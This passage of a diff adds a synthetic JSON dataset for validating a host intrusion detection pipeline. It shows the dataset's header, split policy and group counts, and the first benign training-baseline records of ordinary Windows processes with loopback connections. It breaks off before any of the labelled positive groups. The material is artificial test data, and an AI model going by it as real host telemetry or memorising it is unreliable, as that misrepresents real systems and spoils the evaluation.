@@ -1,0 +1,4416 @@
+{
+  "dataset_version": "1.0.0",
+  "schema_version": "1.0",
+  "seed": 20261201,
+  "content_sha256": "1a307e6c499031e01eefe500b17ed2f2cb471d0b8556c2553be5c7380ef9778c",
+  "validation_disclaimer": "Synthetic dataset validates HIDS pipeline behavior, attribution, persistence, fail-closed controls, and integrity checks. It does NOT establish real-world malware detection rates or zero-day production effectiveness.",
+  "split_policy": {
+    "method": "host_group_and_time_period",
+    "train_hosts": [
+      "Host-Train-A"
+    ],
+    "train_time_periods": [
+      "T1_baseline"
+    ],
+    "eval_hosts": [
+      "Host-Eval-B",
+      "Host-Eval-C"
+    ],
+    "eval_time_periods": [
+      "T2_eval"
+    ]
+  },
+  "group_counts": {
+    "training_baseline": 126,
+    "A_yara_positives": 8,
+    "B_yara_hard_negatives": 7,
+    "C_ml_anomaly_positives": 5,
+    "D_ml_hard_negatives": 6,
+    "E_file_integrity": 8,
+    "F_end_to_end": 7,
+    "total": 167
+  },
+  "training_if_count": 96,
+  "training_lstm_count": 30,
+  "records": [
+    {
+      "id": "TRAIN-IF-001",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (services.exe -> svchost.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "svchost.exe",
+        "parent_name": "services.exe",
+        "size_bytes": 68000,
+        "hour": 17,
+        "connections": [
+          {
+            "raddr": [
+              "127.0.0.1",
+              8080
+            ]
+          }
+        ],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-002",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (userinit.exe -> explorer.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "explorer.exe",
+        "parent_name": "userinit.exe",
+        "size_bytes": 4200000,
+        "hour": 17,
+        "connections": [],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-003",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (explorer.exe -> chrome.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "chrome.exe",
+        "parent_name": "explorer.exe",
+        "size_bytes": 2800000,
+        "hour": 8,
+        "connections": [
+          {
+            "raddr": [
+              "127.0.0.1",
+              8080
+            ]
+          },
+          {
+            "raddr": [
+              "127.0.0.1",
+              8081
+            ]
+          }
+        ],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-004",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (explorer.exe -> msedge.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "msedge.exe",
+        "parent_name": "explorer.exe",
+        "size_bytes": 2950000,
+        "hour": 9,
+        "connections": [
+          {
+            "raddr": [
+              "127.0.0.1",
+              8080
+            ]
+          },
+          {
+            "raddr": [
+              "127.0.0.1",
+              8081
+            ]
+          }
+        ],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-005",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (explorer.exe -> notepad.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "notepad.exe",
+        "parent_name": "explorer.exe",
+        "size_bytes": 210000,
+        "hour": 9,
+        "connections": [],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-006",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (explorer.exe -> code.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "code.exe",
+        "parent_name": "explorer.exe",
+        "size_bytes": 3500000,
+        "hour": 11,
+        "connections": [
+          {
+            "raddr": [
+              "127.0.0.1",
+              8080
+            ]
+          }
+        ],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-007",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (code.exe -> git.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "git.exe",
+        "parent_name": "code.exe",
+        "size_bytes": 48000,
+        "hour": 12,
+        "connections": [
+          {
+            "raddr": [
+              "127.0.0.1",
+              8080
+            ]
+          }
+        ],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-008",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (code.exe -> python.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "python.exe",
+        "parent_name": "code.exe",
+        "size_bytes": 110000,
+        "hour": 13,
+        "connections": [],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-009",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (services.exe -> msiexec.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "msiexec.exe",
+        "parent_name": "services.exe",
+        "size_bytes": 145000,
+        "hour": 14,
+        "connections": [],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-010",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (services.exe -> trustedinstaller.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "trustedinstaller.exe",
+        "parent_name": "services.exe",
+        "size_bytes": 190000,
+        "hour": 15,
+        "connections": [],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-011",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (svchost.exe -> taskhostw.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "taskhostw.exe",
+        "parent_name": "svchost.exe",
+        "size_bytes": 95000,
+        "hour": 10,
+        "connections": [],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-012",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (smss.exe -> wininit.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "wininit.exe",
+        "parent_name": "smss.exe",
+        "size_bytes": 160000,
+        "hour": 16,
+        "connections": [],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-013",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (services.exe -> svchost.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "svchost.exe",
+        "parent_name": "services.exe",
+        "size_bytes": 72096,
+        "hour": 8,
+        "connections": [
+          {
+            "raddr": [
+              "127.0.0.1",
+              8080
+            ]
+          }
+        ],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-014",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (userinit.exe -> explorer.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "explorer.exe",
+        "parent_name": "userinit.exe",
+        "size_bytes": 4204096,
+        "hour": 8,
+        "connections": [],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-015",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (explorer.exe -> chrome.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "chrome.exe",
+        "parent_name": "explorer.exe",
+        "size_bytes": 2804096,
+        "hour": 9,
+        "connections": [
+          {
+            "raddr": [
+              "127.0.0.1",
+              8080
+            ]
+          },
+          {
+            "raddr": [
+              "127.0.0.1",
+              8081
+            ]
+          }
+        ],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-016",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (explorer.exe -> msedge.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "msedge.exe",
+        "parent_name": "explorer.exe",
+        "size_bytes": 2954096,
+        "hour": 10,
+        "connections": [
+          {
+            "raddr": [
+              "127.0.0.1",
+              8080
+            ]
+          },
+          {
+            "raddr": [
+              "127.0.0.1",
+              8081
+            ]
+          }
+        ],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-017",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (explorer.exe -> notepad.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "notepad.exe",
+        "parent_name": "explorer.exe",
+        "size_bytes": 214096,
+        "hour": 10,
+        "connections": [],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-018",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (explorer.exe -> code.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "code.exe",
+        "parent_name": "explorer.exe",
+        "size_bytes": 3504096,
+        "hour": 12,
+        "connections": [
+          {
+            "raddr": [
+              "127.0.0.1",
+              8080
+            ]
+          }
+        ],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-019",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (code.exe -> git.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "git.exe",
+        "parent_name": "code.exe",
+        "size_bytes": 52096,
+        "hour": 13,
+        "connections": [
+          {
+            "raddr": [
+              "127.0.0.1",
+              8080
+            ]
+          }
+        ],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-020",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (code.exe -> python.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "python.exe",
+        "parent_name": "code.exe",
+        "size_bytes": 114096,
+        "hour": 14,
+        "connections": [],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-021",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (services.exe -> msiexec.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "msiexec.exe",
+        "parent_name": "services.exe",
+        "size_bytes": 149096,
+        "hour": 15,
+        "connections": [],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-022",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (services.exe -> trustedinstaller.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "trustedinstaller.exe",
+        "parent_name": "services.exe",
+        "size_bytes": 194096,
+        "hour": 16,
+        "connections": [],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-023",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (svchost.exe -> taskhostw.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "taskhostw.exe",
+        "parent_name": "svchost.exe",
+        "size_bytes": 99096,
+        "hour": 11,
+        "connections": [],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-024",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (smss.exe -> wininit.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "wininit.exe",
+        "parent_name": "smss.exe",
+        "size_bytes": 164096,
+        "hour": 17,
+        "connections": [],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-025",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (services.exe -> svchost.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "svchost.exe",
+        "parent_name": "services.exe",
+        "size_bytes": 76192,
+        "hour": 9,
+        "connections": [
+          {
+            "raddr": [
+              "127.0.0.1",
+              8080
+            ]
+          }
+        ],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-026",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (userinit.exe -> explorer.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "explorer.exe",
+        "parent_name": "userinit.exe",
+        "size_bytes": 4208192,
+        "hour": 9,
+        "connections": [],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-027",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (explorer.exe -> chrome.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "chrome.exe",
+        "parent_name": "explorer.exe",
+        "size_bytes": 2808192,
+        "hour": 10,
+        "connections": [
+          {
+            "raddr": [
+              "127.0.0.1",
+              8080
+            ]
+          },
+          {
+            "raddr": [
+              "127.0.0.1",
+              8081
+            ]
+          }
+        ],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-028",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (explorer.exe -> msedge.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "msedge.exe",
+        "parent_name": "explorer.exe",
+        "size_bytes": 2958192,
+        "hour": 11,
+        "connections": [
+          {
+            "raddr": [
+              "127.0.0.1",
+              8080
+            ]
+          },
+          {
+            "raddr": [
+              "127.0.0.1",
+              8081
+            ]
+          }
+        ],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-029",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (explorer.exe -> notepad.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "notepad.exe",
+        "parent_name": "explorer.exe",
+        "size_bytes": 218192,
+        "hour": 11,
+        "connections": [],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-030",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (explorer.exe -> code.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "code.exe",
+        "parent_name": "explorer.exe",
+        "size_bytes": 3508192,
+        "hour": 13,
+        "connections": [
+          {
+            "raddr": [
+              "127.0.0.1",
+              8080
+            ]
+          }
+        ],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-031",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (code.exe -> git.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "git.exe",
+        "parent_name": "code.exe",
+        "size_bytes": 56192,
+        "hour": 14,
+        "connections": [
+          {
+            "raddr": [
+              "127.0.0.1",
+              8080
+            ]
+          }
+        ],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-032",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (code.exe -> python.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "python.exe",
+        "parent_name": "code.exe",
+        "size_bytes": 118192,
+        "hour": 15,
+        "connections": [],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-033",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (services.exe -> msiexec.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "msiexec.exe",
+        "parent_name": "services.exe",
+        "size_bytes": 153192,
+        "hour": 16,
+        "connections": [],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-034",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (services.exe -> trustedinstaller.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "trustedinstaller.exe",
+        "parent_name": "services.exe",
+        "size_bytes": 198192,
+        "hour": 17,
+        "connections": [],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-035",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (svchost.exe -> taskhostw.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "taskhostw.exe",
+        "parent_name": "svchost.exe",
+        "size_bytes": 103192,
+        "hour": 12,
+        "connections": [],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-036",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (smss.exe -> wininit.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "wininit.exe",
+        "parent_name": "smss.exe",
+        "size_bytes": 168192,
+        "hour": 8,
+        "connections": [],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-037",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (services.exe -> svchost.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "svchost.exe",
+        "parent_name": "services.exe",
+        "size_bytes": 80288,
+        "hour": 10,
+        "connections": [
+          {
+            "raddr": [
+              "127.0.0.1",
+              8080
+            ]
+          }
+        ],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-038",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (userinit.exe -> explorer.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "explorer.exe",
+        "parent_name": "userinit.exe",
+        "size_bytes": 4212288,
+        "hour": 10,
+        "connections": [],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-039",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (explorer.exe -> chrome.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "chrome.exe",
+        "parent_name": "explorer.exe",
+        "size_bytes": 2812288,
+        "hour": 11,
+        "connections": [
+          {
+            "raddr": [
+              "127.0.0.1",
+              8080
+            ]
+          },
+          {
+            "raddr": [
+              "127.0.0.1",
+              8081
+            ]
+          }
+        ],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-040",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (explorer.exe -> msedge.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "msedge.exe",
+        "parent_name": "explorer.exe",
+        "size_bytes": 2962288,
+        "hour": 12,
+        "connections": [
+          {
+            "raddr": [
+              "127.0.0.1",
+              8080
+            ]
+          },
+          {
+            "raddr": [
+              "127.0.0.1",
+              8081
+            ]
+          }
+        ],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-041",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (explorer.exe -> notepad.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "notepad.exe",
+        "parent_name": "explorer.exe",
+        "size_bytes": 222288,
+        "hour": 12,
+        "connections": [],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-042",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (explorer.exe -> code.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "code.exe",
+        "parent_name": "explorer.exe",
+        "size_bytes": 3512288,
+        "hour": 14,
+        "connections": [
+          {
+            "raddr": [
+              "127.0.0.1",
+              8080
+            ]
+          }
+        ],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-043",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (code.exe -> git.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "git.exe",
+        "parent_name": "code.exe",
+        "size_bytes": 60288,
+        "hour": 15,
+        "connections": [
+          {
+            "raddr": [
+              "127.0.0.1",
+              8080
+            ]
+          }
+        ],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-044",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (code.exe -> python.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "python.exe",
+        "parent_name": "code.exe",
+        "size_bytes": 122288,
+        "hour": 16,
+        "connections": [],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-045",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (services.exe -> msiexec.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "msiexec.exe",
+        "parent_name": "services.exe",
+        "size_bytes": 157288,
+        "hour": 17,
+        "connections": [],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-046",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_training_only",
+      "rationale": "Analyst-reviewed benign workstation activity (services.exe -> trustedinstaller.exe).",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sample": {
+        "process_name": "trustedinstaller.exe",
+        "parent_name": "services.exe",
+        "size_bytes": 202288,
+        "hour": 8,
+        "connections": [],
+        "signer_status": "valid"
+      }
+    },
+    {
+      "id": "TRAIN-IF-047",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
